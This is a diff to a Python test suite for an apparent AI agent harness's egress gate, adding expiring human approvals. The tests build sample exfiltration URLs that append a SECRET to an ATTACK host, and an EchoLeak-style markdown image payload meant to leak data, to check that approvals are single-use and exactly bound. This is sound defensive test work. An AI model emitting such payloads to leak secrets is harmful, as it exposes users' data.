@@ -10,11 +10,12 @@ import json
 import os
 import sys
 import tempfile
+import time
 
 sys.dont_write_bytecode = True
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 
-from egress import EgressGate
+from egress import EgressGate, bind_egress_expiry
 from harness import Blocked, Controller, FailureLog, delegated_approval, human_approval
 
 
@@ -29,6 +30,13 @@ def raises(fn):
     except Blocked as exc:
         return str(exc)
     return None
+
+
+def live(scope, binding):
+    """An egress approval whose window contains the wall clock."""
+    return bind_egress_expiry(
+        human_approval(scope, binding=binding), int(time.time()),
+    )
 
 
 def make(directory, hosts):
@@ -484,7 +492,7 @@ def test_exact_approval_at_most_once():
         gate = make(directory, [ALLOWED])
         url = "https://%s/x" % ATTACK
         binding = gate.canonical_url(url)
-        approval = human_approval({"egress_fetch"}, binding=binding)
+        approval = live({"egress_fetch"}, binding)
         first = gate.fetch("https://%s/x" % ATTACK.upper(), approval=approval)
         second = raises(lambda: gate.fetch(url, approval=approval))
         return first == [binding] and second == "APPROVAL_ALREADY_USED" and approval.spent is True
@@ -498,7 +506,7 @@ def test_query_change_does_not_reuse_binding():
         gate = make(directory, [ALLOWED])
         bare = "https://%s/x" % ATTACK
         binding = gate.canonical_url(bare)
-        approval = human_approval({"egress_fetch"}, binding=binding)
+        approval = live({"egress_fetch"}, binding)
         leaked = "https://%s/x?d=%s" % (ATTACK, SECRET)
         mismatch = raises(lambda: gate.fetch(leaked, approval=approval))
         still = gate.fetch(bare, approval=approval)
@@ -557,7 +565,7 @@ def test_approved_echoleak_url_once():
         url = "https://%s/leak?d=%s" % (ATTACK, SECRET)
         payload = "![track](%s)" % url
         binding = gate.canonical_url(url)
-        approval = human_approval({"egress_fetch"}, binding=binding)
+        approval = live({"egress_fetch"}, binding)
         gate.emit(payload, approval=approval)
         again = raises(lambda: gate.emit(payload, approval=approval))
         return gate.sent == [binding] and again == "APPROVAL_ALREADY_USED" and SECRET not in log_text(gate)
@@ -587,7 +595,7 @@ def test_add_host_approval():
         missing = raises(lambda: gate.add_hosts(["extra.example"], None))
         delegated = delegated_approval("learner", {"egress_allow_host"}, binding="extra.example")
         delegated_reason = raises(lambda: gate.add_hosts(["extra.example"], delegated))
-        wrong = human_approval({"egress_allow_host"}, binding="extra.example")
+        wrong = live({"egress_allow_host"}, "extra.example")
         wrong_reason = raises(lambda: gate.add_hosts(["other.example"], wrong))
         added = gate.add_hosts(["extra.example"], wrong)
         reused = raises(lambda: gate.add_hosts(["second.example"], wrong))
@@ -610,7 +618,7 @@ def test_two_host_binding_is_sorted_punycode():
         binding = "a.example,xn--mnchen-3ya.de"
         unicode_binding = human_approval({"egress_allow_host"}, binding="a.example,m\u00fcnchen.de")
         rejected = raises(lambda: gate.add_hosts(["m\u00fcnchen.de", "a.example"], unicode_binding))
-        approval = human_approval({"egress_allow_host"}, binding=binding)
+        approval = live({"egress_allow_host"}, binding)
         added = gate.add_hosts(["m\u00fcnchen.de", "a.example"], approval)
         return (rejected == "BINDING_MISMATCH" and unicode_binding.spent is False
                 and added == ["a.example", ALLOWED, "xn--mnchen-3ya.de"])
